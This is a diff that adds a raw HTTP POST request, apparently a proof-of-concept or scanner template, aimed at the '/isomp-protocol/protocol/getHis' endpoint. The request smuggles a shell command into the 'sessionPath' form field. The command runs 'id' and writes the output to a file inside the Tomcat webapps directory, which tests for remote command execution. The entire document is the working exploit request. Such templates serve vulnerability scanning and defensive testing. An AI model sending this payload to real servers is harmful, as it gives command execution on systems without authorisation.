@@ -1,0 +1,10 @@
+POST /isomp-protocol/protocol/getHis HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 76
+User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS 6_1_6 like Mac OS X) AppleWebKit/535.2 (KHTML, like Gecko) CriOS/32.0.842.0 Mobile/91M133 Safari/535.2
+Accept-Encoding: gzip, deflate, br
+Accept: */*
+Connection: keep-alive
+
+sessionPath=;id>/usr/local/tomcat/webapps/isomp-protocol/cBnIp2Ky.txt;&sid=1
